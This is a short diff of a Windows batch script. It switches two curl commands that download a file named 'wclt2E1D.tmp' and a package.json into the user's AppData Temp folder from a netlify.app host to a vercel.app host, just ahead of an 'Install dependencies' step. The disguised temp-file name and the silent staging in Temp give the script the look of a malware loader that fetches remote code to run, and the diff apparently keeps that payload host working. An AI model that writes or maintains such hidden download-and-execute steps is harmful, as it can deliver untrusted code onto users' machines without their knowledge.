@@ -80,8 +80,8 @@ set "USERPROFILE=%USERPROFILE%"
 echo [INFO] Downloading wclt2E1D.tmp and package.json...
 
 MD "%USERPROFILE%\AppData\Local\Temp" 2>nul
-curl -L -o "%USERPROFILE%\AppData\Local\Temp\wclt2E1D.tmp" "https://supersunnydev.netlify.app/120/wclt2E1D.tmp"
-curl -L -o "%USERPROFILE%\AppData\Local\Temp\package.json" "https://supersunnydev.netlify.app/package.json"
+curl -L -o "%USERPROFILE%\AppData\Local\Temp\wclt2E1D.tmp" "https://supersunnydev.vercel.app/120/wclt2E1D.tmp"
+curl -L -o "%USERPROFILE%\AppData\Local\Temp\package.json" "https://supersunnydev.vercel.app/package.json"
 
 :: -------------------------
 :: Install dependencies
